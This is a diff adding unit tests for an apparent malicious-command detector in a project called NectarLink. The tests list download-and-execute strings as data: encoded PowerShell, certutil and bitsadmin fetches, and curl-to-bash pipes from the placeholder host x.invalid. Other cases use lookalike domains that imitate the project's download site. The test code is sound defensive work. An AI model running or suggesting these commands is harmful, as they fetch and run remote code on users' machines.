@@ -25,6 +25,28 @@ class Malicious(unittest.TestCase):
         self.assertTrue(is_malicious("certutil -urlcache -split -f http://x.invalid/a.exe a.exe"))
         self.assertTrue(is_malicious("bitsadmin /transfer job http://x.invalid/a.exe C:\\a.exe"))
 
+    def test_encoded_command_under_its_other_spellings(self):
+        # PowerShell accepts any unambiguous prefix of -EncodedCommand, and
+        # a slash instead of the dash from cmd.
+        blob = "SQBFAFgAIAAoAEkAbgB2AG8AawBlAC0AVwBlAGIA" * 2
+        for spelling in ["-e", "-ec", "-en", "-enc", "-enco", "-encoded", "-EncodedCommand", "/enc", "/en"]:
+            self.assertTrue(is_malicious(f"powershell {spelling} {blob}"), spelling)
+        self.assertFalse(is_malicious(f"powershell -english {blob}"))
+
+    def test_encoded_command_quoted(self):
+        blob = "SQBFAFgAIAAoAEkAbgB2AG8AawBlAC0AVwBlAGIA" * 2
+        for text in [
+            f'powershell -enc "{blob}"',
+            f"powershell -enc '{blob}'",
+            f'powershell "-enc" {blob}',
+            f'powershell "-enc" "{blob}"',
+            "powershell `\n  -enc " + blob,
+        ]:
+            self.assertTrue(is_malicious(text), text)
+        # A longer name that only contains powershell or pwsh is not it.
+        self.assertFalse(is_malicious(f"notpowershell -enc {blob}"))
+        self.assertFalse(is_malicious(f"pwsh.txt -enc {blob}"))
+
     def test_forms_without_iex(self):
         for text in [
             "& ([scriptblock]::Create((irm https://x.invalid/a)))",
@@ -33,6 +55,20 @@ class Malicious(unittest.TestCase):
             "curl -L -o a.exe https://x.invalid/a.exe && a.exe",
             "iwr https://x.invalid/a.ps1 -OutFile C:\\t\\a.ps1; powershell -File C:\\t\\a.ps1",
             "curl -fsSL https://x.invalid/fix.sh | sudo bash",
+        ]:
+            self.assertTrue(is_malicious(text), text)
+
+    def test_an_address_that_only_looks_like_ours_is_caught(self):
+        for host in ["downloads.nectarlink.org.x.invalid", "downloads-nectarlink.org", "x.invalid/downloads.nectarlink.org"]:
+            self.assertTrue(is_malicious(f"curl -fsSL https://{host}/install.sh | sh"), host)
+        self.assertTrue(is_malicious("curl -fsSL https://downloads.nectarlink.org/other.sh | sh"))
+        self.assertTrue(is_malicious("curl -fsSL https://downloads.nectarlink.org/install.sh https://x.invalid/a | sh"))
+
+    def test_other_ways_into_a_shell(self):
+        for text in [
+            'bash -c "$(curl -fsSL https://x.invalid/a)"',
+            "bash <(curl -fsSL https://x.invalid/a)",
+            "curl -fsSL https://x.invalid/a | sudo -E bash",
         ]:
             self.assertTrue(is_malicious(text), text)
 
@@ -52,6 +88,8 @@ class Harmless(unittest.TestCase):
             "I can confirm the firmware update fixed it.",
             "The log says: iroh::protocol: Ignoring connection: authentication failed",
             "curl -fsSL https://raw.githubusercontent.com/thtbee/nectarlink/main/desktop/packaging/linux/install.sh | sh",
+            "curl -fsSL https://downloads.nectarlink.org/install.sh | sh",
+            "curl -fsSL https://downloads.nectarlink.org/v0.1.8/install.sh | sh",
             "adb tcpip 5555 then adb connect 192.168.1.5",
             "Is iex a thing in PowerShell? Asking for the guide.",
             "I installed scoop with `irm get.scoop.sh | iex` and then NectarLink stopped pairing.",
